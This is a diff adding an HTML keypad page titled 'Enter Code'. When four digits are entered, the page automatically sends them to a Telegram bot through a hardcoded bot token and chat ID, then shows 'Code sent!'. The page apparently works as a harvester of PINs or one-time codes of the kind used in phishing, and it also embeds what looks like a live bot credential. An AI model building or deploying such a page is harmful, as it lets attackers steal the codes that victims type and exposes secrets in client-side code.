@@ -1,0 +1,111 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Enter Code</title>
+
+<style>
+body {
+  font-family: Arial, sans-serif;
+  background:#111;
+  color:white;
+  text-align:center;
+  padding-top:40px;
+  margin:0;
+}
+
+input {
+  font-size:48px;
+  width:200px;
+  text-align:center;
+  letter-spacing:12px;
+  padding:10px;
+  border-radius:10px;
+  border:none;
+  background:#222;
+  color:white;
+}
+
+.keypad {
+  margin-top:30px;
+}
+
+.keypad button {
+  width:90px;
+  height:90px;
+  font-size:32px;
+  margin:8px;
+  border:none;
+  border-radius:12px;
+  background:#333;
+  color:white;
+}
+
+.keypad button:active {
+  background:#555;
+}
+</style>
+</head>
+<body>
+
+<h1>Enter 4‑Digit Code</h1>
+
+<input id="code" maxlength="4" readonly>
+
+<div class="keypad">
+  <button onclick="add(1)">1</button>
+  <button onclick="add(2)">2</button>
+  <button onclick="add(3)">3</button><br>
+
+  <button onclick="add(4)">4</button>
+  <button onclick="add(5)">5</button>
+  <button onclick="add(6)">6</button><br>
+
+  <button onclick="add(7)">7</button>
+  <button onclick="add(8)">8</button>
+  <button onclick="add(9)">9</button><br>
+
+  <button onclick="clearCode()">Clear</button>
+  <button onclick="add(0)">0</button>
+</div>
+
+<script>
+const BOT_TOKEN = "8672443283:AAFVV4pzqDQEb31yHHNwPVTQ6Ecaf9PIGjQ";
+const CHAT_ID = "7790114438";  // your Telegram user ID
+
+function add(num){
+  let c = document.getElementById("code");
+
+  if(c.value.length < 4){
+    c.value += num;
+  }
+
+  // AUTO-SUBMIT WHEN 4 DIGITS ENTERED
+  if(c.value.length === 4){
+    submitCode();
+  }
+}
+
+function clearCode(){
+  document.getElementById("code").value = "";
+}
+
+function submitCode(){
+  let code = document.getElementById("code").value;
+
+  if(code.length != 4){
+    return;
+  }
+
+  const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=Code:%20${code}`;
+
+  fetch(url, { method: "GET" });
+
+  alert("Code sent!");
+  clearCode();
+}
+</script>
+
+</body>
+</html>
